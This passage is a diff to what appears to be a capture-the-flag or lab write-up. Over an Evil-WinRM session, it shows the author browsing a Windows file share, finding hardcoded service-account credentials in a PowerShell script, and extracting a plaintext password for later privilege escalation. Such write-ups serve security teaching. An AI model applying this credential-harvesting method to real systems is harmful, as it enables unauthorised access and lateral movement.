@@ -383,6 +383,54 @@ exit
 ```
 m.reeves Pa$$word!123
 ```
+
+#### But it looks like have the same privilege as the m.white. But m.reeves get access to the c:\shares file
+
+![](assets/Pasted%20image%2020261231190808.png)
+
+#### After a few searching work , I can access to the credential
+
+```
+*Evil-WinRM* PS C:\Users\m.reeves\Documents> cd c:\
+*Evil-WinRM* PS C:\> cd shares
+*Evil-WinRM* PS C:\shares> dir
+
+
+    Directory: C:\shares
+
+
+Mode                 LastWriteTime         Length Name
+----                 -------------         ------ ----
+d-----         10/3/2026   8:10 PM                Company
+d-----         10/3/2026   7:56 PM                IT
+d-----        12/30/2026   5:27 AM                Uploads
+
+
+*Evil-WinRM* PS C:\shares> cd IT
+*Evil-WinRM* PS C:\shares\IT> dir
+
+
+    Directory: C:\shares\IT
+
+
+Mode                 LastWriteTime         Length Name
+----                 -------------         ------ ----
+d-----         10/3/2026   7:58 PM                Docs
+d-----         10/3/2026   4:22 PM                Logs
+d-----         10/3/2026   7:55 PM                Scripts
+d-----         10/3/2026   7:56 PM                Tools
+
+```
+
+```
+cat Publish-CRL.ps1
+
+# --- Service account credentials (used to connect to the CA) --- $caUser = "ORION\svc-pki" $caPass = ConvertTo-SecureString 'Pki@Orion2026!' -AsPlainText -Force $caCred = New-Object System.Management.Automation.PSCredential($caUser, $caPass)
+```
+
+```
+svc-pki:Pki@Orion2026
+```
 ## Privilege Escalation 
 
 
